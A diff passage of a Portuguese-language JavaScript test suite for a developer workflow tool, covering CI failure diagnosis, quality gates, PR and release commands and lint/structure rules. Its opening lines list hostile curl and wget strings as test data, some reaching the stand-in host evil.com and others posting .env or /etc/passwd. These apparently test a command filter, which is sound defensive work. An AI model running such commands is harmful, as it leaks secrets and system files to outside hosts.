     "curl -s localhost.evil.com", "wget evil.com", "curl http://localhost:3000 -x evil.com:80", "curl --config x http://localhost",
     "curl -d @.env http://localhost", "curl -d @/etc/passwd http://localhost",
@@ -1367,7 +2927,25 @@ test("gates: architecture em error falha com arquivo:linha; em warn passa", () =
   writeFileSync(join(d, ".harness/config.json"), JSON.stringify({ architecture: { dataLayer: { mode: "warn" } } }));
   const ok = gates(d);
   assert.equal(ok.status, 0, ok.stderr);
-  assert.match(ok.stdout, /GATES OK: ✓ architecture/);
+  assert.match(ok.stdout, /GATES OK: ✓ architecture \(1 aviso\(s\)\)/);
+  assert.match(ok.stderr, /✓ architecture \([\d.]+s\) — 1 aviso\(s\) em modo warn/);
+  const json = spawnSync(process.execPath, [join(import.meta.dirname, "../plugins/flow/scripts/gates.mjs"), "--json"], { cwd: d, encoding: "utf8" });
+  assert.equal(json.status, 0, json.stderr);
+  const arch = JSON.parse(json.stdout).results.find((r) => r.name === "architecture");
+  assert.equal(arch.ok, true);
+  assert.equal(arch.notices, 1);
+  assert.match(arch.tail, /a\.service\.ts:1/);
+  // Sem achado, nada de contagem.
+  rmSync(join(d, "src"), { recursive: true });
+  const clean = gates(d);
+  assert.equal(clean.status, 0, clean.stderr);
+  assert.match(clean.stdout, /GATES OK: ✓ architecture(?! \()/);
+});
+
+test("layersFindings: soma erros e avisos do resumo do layers", () => {
+  assert.equal(layersFindings("x\nlayers: 2 erro(s), 75 aviso(s) — modo warn, não falha\n"), 77);
+  assert.equal(layersFindings("layers: 0 erro(s), 0 aviso(s)"), 0);
+  assert.equal(layersFindings("layers: nada ligado"), 0);
 });
 
 test("stack: template de ESLint do Next — um bloco por arquivo já soma camada e entre features", async () => {
@@ -1431,72 +3009,57 @@ test("stack: template de ESLint do Next — níveis do design atômico só impor
 });
 
 test("forge ci: cota do Actions e startup_failure viram falha de infraestrutura (exit 4)", () => {
-  const d = mkdtempSync(join(tmpdir(), "forge-infra-"));
-  execFileSync("git", ["init", "-q", "-b", "main"], { cwd: d });
-  execFileSync("git", ["remote", "add", "origin", "https://github.com/acme/app.git"], { cwd: d });
-  const bin = mkdtempSync(join(tmpdir(), "forge-bin-"));
-  const job = (name, id, conclusion) => ({ __typename: "CheckRun", name, workflowName: "CI", status: "COMPLETED", conclusion, detailsUrl: `https://github.com/acme/app/actions/runs/9/job/${id}` });
+  const g = fakeGh();
+  const job = (name, id, conclusion, run = 9) => checkRun(name, run, "completed", conclusion.toLowerCase(), id);
   const billing = [{ message: "The job was not started because recent account payments have failed or your spending limit needs to be increased. Please check the 'Billing & plans' section of your settings" }];
-  const write = (name, o) => writeFileSync(join(bin, name), JSON.stringify(o));
-  // gh falso: responde pelo tipo de chamada (checks do PR, sha do PR, anotações do job, runs do commit).
-  writeFileSync(join(bin, "gh"), `#!/bin/sh
-printf '%s\\n' "$*" >> "${bin}/calls.log"
-case "$*" in
-  *statusCheckRollup*) exec cat "${bin}/checks.json";;
-  *headRefOid*) echo '{"headRefOid":"abc123"}'; exit 0;;
-  *annotations*) id=$(echo "$*" | sed -E 's#.*check-runs/([0-9]+)/.*#\\1#'); exec cat "${bin}/notes-$id.json";;
-  "run list"*) exec cat "${bin}/runs.json";;
-esac
-exit 1
-`, { mode: 0o755 });
-  const forge = (...args) => spawnSync(process.execPath, [join(import.meta.dirname, "../plugins/flow/scripts/forge.mjs"), ...args], { cwd: d, encoding: "utf8", env: { ...process.env, PATH: `${bin}:${process.env.PATH}`, FORGE_RETRY_DELAYS: "" } });
-  write("checks.json", { statusCheckRollup: [job("security", 1, "FAILURE"), job("quality", 2, "SKIPPED")] });
-  write("notes-1.json", billing);
-  write("runs.json", []);
+  const ci = { id: 9, name: "CI", status: "completed", conclusion: "failure" };
+  const set = (checks, runs = [ci]) => ciRoutes(g, { runs, checks });
+  const notes = (id, o) => g.route(`GET ${R}/check-runs/${id}/annotations`, o);
+  set([job("security", 1, "FAILURE"), job("quality", 2, "SKIPPED")]);
+  notes(1, billing);
   // Só falha por cota: exit 4, com a causa na saída.
-  let r = forge("ci", "wait", "5", "--interval", "0");
+  let r = g.forge("ci", "wait", "5", "--interval", "0");
   assert.equal(r.status, 4, r.stdout + r.stderr);
   assert.match(r.stdout, /CI: failure \(infraestrutura, não a branch\)/);
   assert.match(r.stdout, /failure CI \/ security .*\[cota ou limite de gasto do Actions/);
   // Job irmão cancelado não impede o exit 4; ci status em texto mostra a causa.
-  write("checks.json", { statusCheckRollup: [job("security", 1, "FAILURE"), job("quality", 2, "CANCELLED")] });
-  r = forge("ci", "wait", "5", "--interval", "0");
+  set([job("security", 1, "FAILURE"), job("quality", 2, "CANCELLED")]);
+  r = g.forge("ci", "wait", "5", "--interval", "0");
   assert.equal(r.status, 4, r.stdout + r.stderr);
-  assert.match(forge("ci", "status", "5").stdout, /failure +CI \/ security +\(run 9\) +\[cota ou limite de gasto/);
+  assert.match(g.forge("ci", "status", "5").stdout, /failure +CI \/ security +\(run 9\) +\[cota ou limite de gasto/);
   // Só cancelado, sem falha: exit 1, como antes.
-  write("checks.json", { statusCheckRollup: [job("quality", 2, "CANCELLED")] });
-  assert.equal(forge("ci", "wait", "5", "--interval", "0").status, 1);
+  set([job("quality", 2, "CANCELLED")]);
+  assert.equal(g.forge("ci", "wait", "5", "--interval", "0").status, 1);
   // Falha comum junto da cota: exit 1 (há o que corrigir na branch).
-  write("checks.json", { statusCheckRollup: [job("security", 1, "FAILURE"), job("lint", 3, "FAILURE")] });
-  write("notes-3.json", [{ message: "Process completed with exit code 1." }]);
-  const lint = (id) => ({ ...job("lint", id, "FAILURE"), detailsUrl: `https://github.com/acme/app/actions/runs/10/job/${id}` });
-  write("checks.json", { statusCheckRollup: [job("security", 1, "FAILURE"), lint(3)] });
-  r = forge("ci", "wait", "5", "--interval", "0");
+  notes(3, [{ message: "Process completed with exit code 1." }]);
+  set([job("security", 1, "FAILURE"), job("lint", 3, "FAILURE", 10)]);
+  r = g.forge("ci", "wait", "5", "--interval", "0");
   assert.equal(r.status, 1, r.stdout + r.stderr);
   // Cota: uma consulta de anotação por run, não por job.
-  write("checks.json", { statusCheckRollup: [job("security", 1, "FAILURE"), job("test", 5, "FAILURE")] });
-  writeFileSync(join(bin, "calls.log"), "");
-  r = forge("ci", "wait", "5", "--interval", "0");
+  set([job("security", 1, "FAILURE"), job("test", 5, "FAILURE")]);
+  g.clearCalls();
+  r = g.forge("ci", "wait", "5", "--interval", "0");
   assert.equal(r.status, 4, r.stdout + r.stderr);
-  assert.equal(readFileSync(join(bin, "calls.log"), "utf8").match(/annotations/g).length, 1);
+  assert.equal(g.calls().filter((c) => /annotations/.test(c)).length, 1);
   // Workflow que nem começou (startup_failure, sem job): sem checks no PR, aparece pelo run do commit.
-  write("checks.json", { statusCheckRollup: [] });
-  write("runs.json", [{ databaseId: 77, workflowName: "Deploy", conclusion: "startup_failure", url: "https://github.com/acme/app/actions/runs/77" }, { databaseId: 78, workflowName: "CI", conclusion: "success", url: "u" }]);
-  r = forge("ci", "wait", "5", "--interval", "0", "--appear", "0");
+  set([], [{ id: 77, name: "Deploy", status: "completed", conclusion: "startup_failure", html_url: "https://github.com/acme/app/actions/runs/77" }, { id: 78, name: "CI", status: "completed", conclusion: "success", html_url: "u" }]);
+  r = g.forge("ci", "wait", "5", "--interval", "0", "--appear", "0");
   assert.equal(r.status, 4, r.stdout + r.stderr);
   assert.match(r.stdout, /failure Deploy run=77 .*\[workflow não iniciou \(startup_failure\)/);
-  const st = JSON.parse(forge("ci", "status", "5", "--json").stdout);
+  const st = JSON.parse(g.forge("ci", "status", "5", "--json").stdout);
   assert.deepEqual(st.checks.map((c) => [c.name, c.status, c.cause]), [["Deploy", "failure", "startup_failure"]]);
   // Consulta do diagnóstico falhando: só aviso, o estado fica o mesmo.
-  write("checks.json", { statusCheckRollup: [job("lint", 4, "FAILURE")] });
-  r = forge("ci", "wait", "5", "--interval", "0");
+  set([job("lint", 4, "FAILURE")]);
+  r = g.forge("ci", "wait", "5", "--interval", "0");
   assert.equal(r.status, 1, r.stdout + r.stderr);
   assert.match(r.stderr, /aviso: diagnóstico da CI/);
-  // CI verde: nenhuma consulta de diagnóstico.
-  write("checks.json", { statusCheckRollup: [job("lint", 4, "SUCCESS")] });
-  writeFileSync(join(bin, "calls.log"), "");
-  assert.equal(forge("ci", "wait", "5", "--interval", "0").status, 0);
-  assert.doesNotMatch(readFileSync(join(bin, "calls.log"), "utf8"), /annotations|run list|headRefOid/);
+  // CI verde: nenhuma consulta de diagnóstico (só a leitura dos checks: PR, runs, check runs e status).
+  set([job("lint", 4, "SUCCESS")]);
+  g.clearCalls();
+  assert.equal(g.forge("ci", "wait", "5", "--interval", "0").status, 0);
+  assert.equal(g.calls().length, 4);
+  assert.doesNotMatch(g.calls().join("\n"), /annotations/);
+  onlyRest(g.calls());
 });
 
 // ---------- gates por SHA e git hooks (#2) ----------
@@ -1747,7 +3310,11 @@ const dev = args.match(/^issue develop \\d+ .*--name (\\S+) --base (\\S+)/);
 if (dev) require("child_process").execFileSync("git", ["--git-dir", "${remote}", "branch", dev[1], dev[2]]);
 const stdin = (() => { try { return process.stdin.isTTY ? "" : fs.readFileSync(0, "utf8"); } catch { return ""; } })();
 fs.appendFileSync("${bin}/calls.jsonl", JSON.stringify({ args, stdin }) + "\\n");
-const hit = JSON.parse(fs.readFileSync("${bin}/routes.json", "utf8")).find(([k]) => args.includes(k));
+// Chave "MÉTODO rota" casa a rota REST inteira (sem a query); as demais, um trecho dos argumentos.
+const av = process.argv.slice(2);
+const x = av.indexOf("-X");
+const rest = av[0] === "api" ? (x > 0 ? av[x + 1] : "GET") + " " + (av.find((a) => /^repos\\//.test(a)) ?? av[1] ?? "").split("?")[0] : null;
+const hit = JSON.parse(fs.readFileSync("${bin}/routes.json", "utf8")).find(([k]) => (/^(GET|POST|PATCH|PUT|DELETE) /.test(k) ? rest === k : args.includes(k)));
 if (!hit) { console.error("rota inesperada: " + args); process.exit(1); }
 process.stdout.write(typeof hit[1] === "string" ? hit[1] : JSON.stringify(hit[1]));
 `, { mode: 0o755 });
@@ -1768,6 +3335,11 @@ process.stdout.write(typeof hit[1] === "string" ? hit[1] : JSON.stringify(hit[1]
   const remoteHas = (b) => spawnSync("git", ["rev-parse", "--verify", "--quiet", `refs/heads/${b}`], { cwd: remote }).status === 0;
   return { d, git, forge, forgeAt, calls, remote, remoteHas, setRoutes };
 }
+// PR, repo e lista de PRs no formato da API REST.
+const prRest = (n, head, base, extra = {}) => [`GET ${R}/pulls/${n}`, { number: n, html_url: `u${n}`, state: "closed", merged: true, merged_at: "2026-01-01T00:00:00Z", head: { ref: head, sha: "x" }, base: { ref: base }, mergeable: null, title: "feat: a", body: "", draft: false, merge_commit_sha: null, user: { login: "a" }, ...extra }];
+const openPr = { state: "open", merged: false, merged_at: null };
+const repoRest = (defaultBranch) => [`GET ${R}`, { full_name: "acme/app", default_branch: defaultBranch, html_url: "u" }];
+const closeRoutes = (...ns) => ns.flatMap((n) => [[`PATCH ${R}/issues/${n}`, issueJson(n, { state: "closed" })], [`POST ${R}/issues/${n}/comments`, {}]]);
 const issueJson = (n, extra = {}) => ({ number: n, title: `Issue ${n}`, state: "open", html_url: `u${n}`, user: { login: "ana" }, labels: [], body: "", ...extra });
 
 test("forge start: confere a issue, cria a branch a partir do remoto, liga e publica", () => {
@@ -1794,7 +3366,7 @@ test("forge start: confere a issue, cria a branch a partir do remoto, liga e pub
 });
 
 test("forge pr create: pré-checagem de gates no SHA, remoto, base, título e Closes; --skip-checks registra o motivo", () => {
-  const { d, git, forge, calls } = flowRepo([["issues/5", issueJson(5)], ["issue develop", ""], ["pr create", "https://github.com/acme/app/pull/12"], ["pr list", []]]);
+  const { d, git, forge, calls } = flowRepo([["issues/5", issueJson(5)], ["issue develop", ""], [`POST ${R}/pulls`, { number: 12, html_url: "https://github.com/acme/app/pull/12" }], [`GET ${R}/pulls`, []], ["api user", { login: "ana" }], [`POST ${R}/issues/12/assignees`, {}]]);
   assert.equal(forge("start", "5", "--type", "feat").status, 0);
   writeFileSync(join(d, "a.txt"), "a");
   git("add", ".");
@@ -1802,7 +3374,7 @@ test("forge pr create: pré-checagem de gates no SHA, remoto, base, título e Cl
   let r = forge("pr", "create", "--base", "main", "--title", "ajustes", "--body", "corpo");
   assert.equal(r.status, 1);
   for (const re of [/gates missing/, /HEAD local não é o que está em origin\/feat\/5/, /título: .*Conventional/, /Closes #5/]) assert.match(r.stderr, re);
-  assert.ok(!calls().some((c) => c.args.startsWith("pr create")), "nada criado");
+  assert.ok(!calls().some((c) => c.args.includes("-X POST repos/acme/app/pulls ")), "nada criado");
 
   git("push", "-q");
   writeGatesState(d, { ok: true, complete: true, results: [{ name: "test", ok: true, code: 0, secs: 1 }] });
@@ -1820,8 +3392,8 @@ test("forge pr create: pré-checagem de gates no SHA, remoto, base, título e Cl
   assert.equal(forge("pr", "create", "--base", "main", "--title", "feat: a", "--body", "Closes #5", "--skip-checks").status, 2, "sem motivo");
   r = forge("pr", "create", "--base", "main", "--title", "feat: a", "--body", "Closes #5", "--skip-checks", "base com só docs; rebase depois");
   assert.equal(r.status, 0, r.stderr);
-  const created = calls().find((c) => c.args.startsWith("pr create"));
-  assert.match(created.stdin, /^Closes #5\n\n> Pré-checagem do `forge pr create` pulada: base com só docs; rebase depois\n> - a branch está 1 commit/);
+  const created = calls().find((c) => c.args.includes("-X POST repos/acme/app/pulls "));
+  assert.match(JSON.parse(created.stdin).body, /^Closes #5\n\n> Pré-checagem do `forge pr create` pulada: base com só docs; rebase depois\n> - a branch está 1 commit/);
 
   git("merge", "-q", "--no-edit", "origin/main");
   git("push", "-q");
@@ -1834,18 +3406,18 @@ test("forge pr create: pré-checagem de gates no SHA, remoto, base, título e Cl
 const r0remote = (d) => spawnSync("git", ["remote", "get-url", "origin"], { cwd: d, encoding: "utf8" }).stdout.trim();
 
 test("forge pr finish: volta à base, apaga a branch, fecha a issue da branch e deixa a do corpo pendente", () => {
-  const pr = { number: 12, url: "u", state: "MERGED", headRefName: "feat/5", baseRefName: "main", headRefOid: "x", mergeable: "UNKNOWN", title: "feat: a", body: "Closes #9", isDraft: false, mergeCommit: null };
+  const pr = (extra) => prRest(12, "feat/5", "main", { body: "Closes #9", ...extra });
   const { d, git, forge, calls, setRoutes } = flowRepo([["issues/5", issueJson(5)], ["issue develop", ""]]);
   assert.equal(forge("start", "5", "--type", "feat").status, 0);
   writeFileSync(join(d, "a.txt"), "a");
   git("add", ".");
   git("commit", "-q", "-m", "feat: a");
   git("push", "-q", "origin", "feat/5", "feat/5:main");
-  const repoView = ["repo view", { nameWithOwner: "acme/app", defaultBranchRef: { name: "trunk" }, url: "u" }];
-  setRoutes([["pr view 12", { ...pr, state: "OPEN" }], repoView]);
+  const repoView = repoRest("trunk");
+  setRoutes([pr(openPr), repoView]);
   assert.match(forge("pr", "finish", "12").stderr, /PR #12 está open, não mesclado/);
   // base main não é a padrão (trunk): o GitHub não fecha nada sozinho
-  setRoutes([["pr view 12", pr], repoView, ["issues/5", issueJson(5)], ["issues/9", issueJson(9)], ["issue close", ""]]);
+  setRoutes([pr(), repoView, [`GET ${R}/issues/5`, issueJson(5)], [`GET ${R}/issues/9`, issueJson(9)], ["issues/5/comments", []], ["issues/9/comments", []], ...closeRoutes(5, 9)]);
   const r = forge("pr", "finish", "12");
   assert.equal(r.status, 0, r.stderr);
   assert.equal(git("branch", "--show-current").stdout.trim(), "main");
@@ -1853,13 +3425,13 @@ test("forge pr finish: volta à base, apaga a branch, fecha a issue da branch e 
   assert.equal(git("rev-parse", "--verify", "--quiet", "refs/heads/feat/5").status, 1, "branch apagada");
   assert.match(r.stdout, /issues fechadas: #5/);
   assert.match(r.stdout, /pendente: #9 \(veio do corpo/);
-  const closes = calls().filter((c) => c.args.startsWith("issue close"));
-  assert.deepEqual(closes.map((c) => c.args.split(" ")[2]), ["5"]);
-  assert.match(closes[0].args, /mesclado na main/);
+  const patched = () => calls().filter((c) => /-X PATCH repos\/acme\/app\/issues\/\d+/.test(c.args)).map((c) => c.args.match(/issues\/(\d+)/)[1]);
+  assert.deepEqual(patched(), ["5"]);
+  assert.match(calls().find((c) => c.args.includes("-X POST repos/acme/app/issues/5/comments")).stdin, /mesclado na main/);
   assert.equal(forge("pr", "finish", "12", "--close-body").status, 0);
-  assert.ok(calls().some((c) => c.args.startsWith("issue close 9")));
+  assert.ok(patched().includes("9"));
   // base padrão: o GitHub fecha as do corpo; a que seguir aberta vira pendente
-  setRoutes([["pr view 12", pr], ["repo view", { nameWithOwner: "acme/app", defaultBranchRef: { name: "main" }, url: "u" }], ["issues/5", issueJson(5, { state: "closed" })], ["issues/9", issueJson(9)]]);
+  setRoutes([pr(), repoRest("main"), ["issues/5", issueJson(5, { state: "closed" })], ["issues/9", issueJson(9)]]);
   assert.match(forge("pr", "finish", "12").stdout, /pendente: #9 \(base padrão, mas o GitHub não fechou/);
 });
 
@@ -1883,8 +3455,8 @@ test("forge start --worktree e pr finish do checkout principal removem o worktre
   wgit("add", "c.txt");
   wgit("commit", "-q", "-m", "fix: c");
   wgit("push", "-q", "origin", "fix/7", "fix/7:main");
-  const pr = { number: 13, url: "u", state: "MERGED", headRefName: "fix/7", baseRefName: "main", headRefOid: "x", mergeable: "UNKNOWN", title: "fix: c", body: "Closes #7", isDraft: false, mergeCommit: null };
-  setRoutes([["pr view 13", pr], ["repo view", { nameWithOwner: "acme/app", defaultBranchRef: { name: "main" }, url: "u" }], ["issues/7", issueJson(7, { state: "closed" })]]);
+  const pr = prRest(13, "fix/7", "main", { title: "fix: c", body: "Closes #7" });
+  setRoutes([pr, repoRest("main"), ["issues/7", issueJson(7, { state: "closed" })]]);
   assert.match(forgeAt(out.worktree, "pr", "finish", "13").stderr, /rode do checkout principal/);
   const f = forge("pr", "finish", "13");
   assert.equal(f.status, 0, f.stderr);
@@ -1907,7 +3479,7 @@ test("forge release watch: espera o run do commit da produção e mostra a tag",
   // --pr: o commit de merge do PR, não o topo da produção (que pode ser o commit [skip ci] da release)
   git("commit", "-q", "--allow-empty", "-m", "chore(release): 1.2.0 [skip ci]");
   git("push", "-q", "origin", "main");
-  setRoutes([["pr view 12", { number: 12, url: "u", state: "MERGED", headRefName: "feat/5", baseRefName: "main", headRefOid: "x", mergeable: "UNKNOWN", title: "t", body: "", isDraft: false, mergeCommit: { oid: sha } }], ["run list", [run("completed", "success")]]]);
+  setRoutes([prRest(12, "feat/5", "main", { merge_commit_sha: sha }), ["run list", [run("completed", "success")]]]);
   assert.equal(forge("release", "watch", "--workflow", "release.yml", "--pr", "12").status, 0);
   assert.equal(forge("release", "watch", "--workflow", "release.yml", "--pr").status, 2);
   setRoutes([["run list", [run("completed", "failure")]]]);
@@ -1927,7 +3499,7 @@ test("forge release sync: behind (0 N), diverged e in-sync (1 0) com o PR de sin
   git("push", "-q", "origin", "main:develop");
   git("commit", "-q", "--allow-empty", "-m", "chore(release): 1.0.0 [skip ci]");
   git("push", "-q", "origin", "main");
-  setRoutes([["pr list --repo acme/app --state open", [{ number: 30, title: "chore(release): sincroniza", headRefName: "main", baseRefName: "develop", author: { login: "bot" }, url: "u30", isDraft: false }]]]);
+  setRoutes([[`GET ${R}/pulls`, [prRest(30, "main", "develop", { ...openPr, title: "chore(release): sincroniza" })[1]]]]);
   let r = forge("release", "sync", "--json");
   assert.equal(r.status, 1);
   let s = JSON.parse(r.stdout);
@@ -1945,7 +3517,7 @@ test("forge release sync: behind (0 N), diverged e in-sync (1 0) com o PR de sin
   git("switch", "-q", "develop");
   git("commit", "-q", "--allow-empty", "-m", "feat: própria");
   git("push", "-q", "origin", "develop");
-  setRoutes([["pr list", []]]);
+  setRoutes([[`GET ${R}/pulls`, []]]);
   s = JSON.parse(forge("release", "sync", "--json").stdout);
   assert.equal(s.state, "diverged");
   assert.equal(s.pr, null);
@@ -1982,15 +3554,15 @@ test("forge pr finish: release PR recebe Closes por linha inteira e falha de pul
   git("switch", "-q", "-c", "develop", "origin/main");
   git("commit", "-q", "--allow-empty", "-m", "chore: local");
   git("switch", "-q", "feat/1");
-  const pr = { number: 20, url: "u", state: "MERGED", headRefName: "feat/1", baseRefName: "develop", headRefOid: "x", mergeable: "UNKNOWN", title: "feat: um", body: "", isDraft: false, mergeCommit: null };
-  const rel = { number: 40, url: "u40", state: "OPEN", headRefName: "develop", baseRefName: "main", headRefOid: "y", mergeable: "MERGEABLE", title: "release", body: "## PRs\n- #12 outro\nCloses #12", isDraft: false, mergeCommit: null };
-  setRoutes([["pr view 20", pr], ["pr view 40", rel], ["repo view", { nameWithOwner: "acme/app", defaultBranchRef: { name: "main" }, url: "u" }], ["issues/1", issueJson(1)], ["issue close", ""], ["pr list", [{ number: 40, title: "release", headRefName: "develop", baseRefName: "main", author: { login: "a" }, url: "u40", isDraft: false }]], ["api -X PATCH", ""]]);
+  const pr = prRest(20, "feat/1", "develop", { title: "feat: um" });
+  const rel = prRest(40, "develop", "main", { ...openPr, title: "release", body: "## PRs\n- #12 outro\nCloses #12" });
+  setRoutes([pr, rel, repoRest("main"), [`GET ${R}/issues/1`, issueJson(1)], ["issues/1/comments", []], ...closeRoutes(1), [`GET ${R}/pulls`, [rel[1]]], [`PATCH ${R}/pulls/40`, {}]]);
   const r = forge("pr", "finish", "20");
   assert.equal(r.status, 0, r.stderr);
   assert.match(r.stdout, /aviso: pull --ff-only origin develop falhou/);
   assert.match(r.stdout, /issues fechadas: #1/);
   assert.match(r.stdout, /PR de release #40 atualizado/);
-  const patch = calls().find((c) => c.args.startsWith("api -X PATCH"));
+  const patch = calls().find((c) => c.args.includes("-X PATCH repos/acme/app/pulls/40"));
   assert.match(patch.stdin, /- #20 feat: um\nCloses #1\n$/, "Closes #12 não esconde o Closes #1");
   assert.ok(d);
 });
@@ -2029,6 +3601,8 @@ test("templates de lint: limites por função no Biome e no ESLint", async () =>
   assert.equal(c.noExcessiveLinesPerFunction.options.maxLines, 60);
   const off = (needle) => biome.overrides.find((o) => o.includes.some((i) => i.includes(needle)) && o.linter?.rules?.complexity);
   assert.equal(off(".spec.ts").linter.rules.complexity.noExcessiveLinesPerFunction, "off");
+  // e2e do Nest (test/*.e2e-spec.ts) não casam com **/*.spec.ts: precisam do padrão próprio (#196).
+  assert.equal(off(".e2e-spec.ts").linter.rules.complexity.noExcessiveCognitiveComplexity, "off");
   assert.equal(off("components/ui").linter.rules.complexity.noExcessiveCognitiveComplexity, "off");
 
   const { nextLimits } = await import("../plugins/stack/templates/eslint/next-layers.mjs");
@@ -2114,9 +3688,50 @@ test("structure next: elementos nativos, layout e exceções", () => {
   assert.deepEqual(r("<button>ok</button>", "components/ui/button.tsx"), []);
   assert.deepEqual(r("<main>x</main>"), ["layout-fora-do-template"]);
   assert.deepEqual(r('<div className="max-w-screen-lg" />'), ["layout-fora-do-template"]);
+  // Limite de elemento em unidade relativa a ele não é container; largura fixa continua achado.
+  assert.deepEqual(r('<div className="max-w-[85%] rounded" />'), []);
+  assert.deepEqual(r('<p className="max-w-[60ch]" />'), []);
+  assert.deepEqual(r('<img className="max-w-[12.5%]" />'), []);
+  assert.deepEqual(r('<div className="max-w-[1150px]" />'), ["layout-fora-do-template"]);
+  assert.deepEqual(r('<div className="max-w-[40rem]" />'), ["layout-fora-do-template"]);
+  assert.deepEqual(r('<div className="max-w-[calc(100%-2rem)]" />'), ["layout-fora-do-template"]);
   assert.deepEqual(r("<main>x</main>", "components/templates/page-template.tsx"), []);
   assert.deepEqual(rulesOf(checkNextFile("features/o/v.tsx", "<main />", { mode: "error", allow: ["features/o/**"] })), []);
   assert.deepEqual(rulesOf(checkNextFile("features/o/v.tsx", "<main />", { mode: "error", rules: { "layout-fora-do-template": "off" } })), []);
+});
+
+test("structure next: cor crua do Tailwind em vez de token do tema", () => {
+  const r = (src, f = "features/o/list/view/v.tsx", cfg = { mode: "error" }) => checkNextFile(f, src, cfg).map((x) => [x.rule, x.level]);
+  assert.deepEqual(r('<span className="text-emerald-600 dark:text-emerald-400" />'), [["cor-crua", "warn"], ["cor-crua", "warn"]], "sinal: fica em aviso no mode error");
+  assert.strictEqual(r('<div className="bg-red-500/10 border-blue-950" />').length, 2);
+  assert.strictEqual(r('<div className="hover:bg-gray-50 md:from-sky-300 to-red-500" />').length, 3);
+  assert.strictEqual(r('<div className="border-t-blue-500 border-x-red-500 ring-offset-sky-200 drop-shadow-gray-900 inset-ring-rose-50" />').length, 5);
+  assert.deepEqual(r('<div className="bg-gradient-to-r" />'), []);
+  assert.deepEqual(r('// bg-blue-500\n/* text-red-500 */\n<div />'), [], "comentário não conta");
+  assert.deepEqual(r('<div className="text-blue-500" />', "features/o/list/view/v.test.tsx"), [], "teste fica");
+  assert.deepEqual(r('<div className="text-blue-500" />', "components/atoms/x.stories.tsx"), [], "story fica");
+  assert.deepEqual(rulesOf(checkNextFile("features/o/v.tsx", '<div className="text-blue-500" />', { mode: "error", allow: ["features/o/**"] })), []);
+  assert.deepEqual(r('<div className="bg-primary text-muted-foreground border-destructive" />'), []);
+  assert.deepEqual(r('<div className="text-white bg-black text-red-custom" />'), [], "branco, preto e nome próprio não são a paleta");
+  assert.deepEqual(r('<div className="text-blue-500" />', "components/ui/badge.tsx"), [], "código gerado fica");
+  assert.deepEqual(r('const c = "text-blue-500";', "features/o/list/view-model/get.ts"), [], "só .tsx");
+  assert.deepEqual(r('<div className="text-blue-500" />', "features/o/list/view/v.tsx", { mode: "error", rules: { "cor-crua": "error" } }), [["cor-crua", "error"]]);
+});
+
+test("structure next: só organismo chama view-model, e só o hook use-*", () => {
+  const r = (f, spec, cfg = { mode: "error" }) => checkNextFile(f, `import { x } from "${spec}";`, cfg).map((x) => [x.rule, x.level]);
+  const found = [["componente-importa-view-model", "warn"]];
+  assert.deepEqual(r("features/o/components/organisms/form.tsx", "../../list/view-model/use-list-view-model"), []);
+  assert.deepEqual(r("features/o/components/organisms/form.tsx", "../../list/view-model/get-list-view-model"), found);
+  assert.deepEqual(r("features/o/components/molecules/item.tsx", "../../list/view-model/use-list-view-model"), found);
+  assert.deepEqual(r("features/o/components/atoms/mark.tsx", "../../list/view-model/use-list-view-model"), found);
+  assert.deepEqual(r("components/templates/page.tsx", "@/features/o/list/view-model/use-list-view-model"), found);
+  assert.deepEqual(r("features/o/components/organisms/form.tsx", "@/features/o/list/view-model/use-list-view-model"), []);
+  assert.deepEqual(r("features/o/components/organisms/form.tsx", "@/features/o/list/view-model"), found);
+  assert.deepEqual(r("features/o/components/por-area/form.tsx", "../../list/view-model/use-list-view-model"), []);
+  assert.deepEqual(r("features/o/list/view/list-view.tsx", "../view-model/use-list-view-model"), []);
+  assert.deepEqual(rulesOf(checkNextFile("features/o/components/molecules/item.tsx", 'import type { M } from "../../list/view-model/get-list-view-model";', { mode: "error" })), []);
+  assert.deepEqual(r("features/o/components/molecules/item.tsx", "../../list/view-model/use-list-view-model", { mode: "error", rules: { "componente-importa-view-model": "error" } }), [["componente-importa-view-model", "error"]]);
 });
 
 test("structure next: components sem pastas de nível dá um aviso por pasta", () => {
@@ -2128,14 +3743,14 @@ test("structure next: components sem pastas de nível dá um aviso por pasta", (
 
 test("structure: varre tsx, ignora teste e respeita as roots", () => {
   const d = tree({
-    "apps/web/features/o/list/view/v.tsx": "<main />",
-    "apps/web/features/o/list/view/v.test.tsx": "<main />",
+    "apps/web/features/o/list/view/list-view.tsx": "<main />",
+    "apps/web/features/o/list/view/list-view.test.tsx": "<main />",
     "apps/api/src/modules/o/controllers/a.controller.ts": "@Get()\n@Post()\n@XDocs()",
   });
   const r = checkStructure(d, { next: { mode: "error", roots: ["apps/web"] }, nest: { mode: "warn", roots: ["apps/api/src"] } });
   assert.deepEqual(r.findings.map((f) => [f.file, f.level]).sort(), [
     ["apps/api/src/modules/o/controllers/a.controller.ts", "warn"],
-    ["apps/web/features/o/list/view/v.tsx", "error"],
+    ["apps/web/features/o/list/view/list-view.tsx", "error"],
   ]);
   assert.equal(r.ok, false);
   assert.equal(checkStructure(d, { next: { mode: "off" }, nest: { mode: "warn", roots: ["apps/api/src"] } }).ok, true);
@@ -2247,6 +3862,24 @@ test("gates: duplication em warn mostra a saída sem reprovar; em error reprova"
   }
 });
 
+test("gates: gate warnOnly morto por sinal reprova", () => {
+  const bin = dir({ npm: "#!/bin/sh\nkill -9 $$\n" });
+  chmodSync(join(bin, "npm"), 0o755);
+  const d = dir({ "package.json": pkg({ scripts: { "dup:check": "jscpd ." } }) });
+  mkdirSync(join(d, ".harness"));
+  writeFileSync(join(d, ".harness/config.json"), "{}");
+  execFileSync("git", ["init", "-q"], { cwd: d });
+  const run = (...args) => spawnSync(process.execPath, [join(import.meta.dirname, "../plugins/flow/scripts/gates.mjs"), ...args], { cwd: d, encoding: "utf8", env: { ...process.env, PATH: `${bin}:${process.env.PATH}` } });
+  const r = run();
+  assert.equal(r.status, 1, r.stderr);
+  assert.match(r.stdout, /GATES FALHARAM: ✗ duplication/);
+  assert.match(r.stderr, /✗ duplication \(.*\) morto por SIGKILL/);
+  assert.doesNotMatch(r.stderr, /só aviso/);
+  const json = JSON.parse(run("--json").stdout);
+  assert.equal(json.ok, false);
+  assert.equal(json.results[0].signal, "SIGKILL");
+});
+
 test("gates: duplication em steps explícito, modo inválido e warnOnly no --list", () => {
   const none = dir({ "package.json": pkg({ scripts: { lint: "eslint ." } }) });
   assert.ok(resolveGates(none, { name: "npm" }, { steps: ["lint", "duplication"] }).skipped.some((s) => s.name === "duplication"));
@@ -2257,4 +3890,50 @@ test("gates: duplication em steps explícito, modo inválido e warnOnly no --lis
   execFileSync("git", ["init", "-q"], { cwd: d });
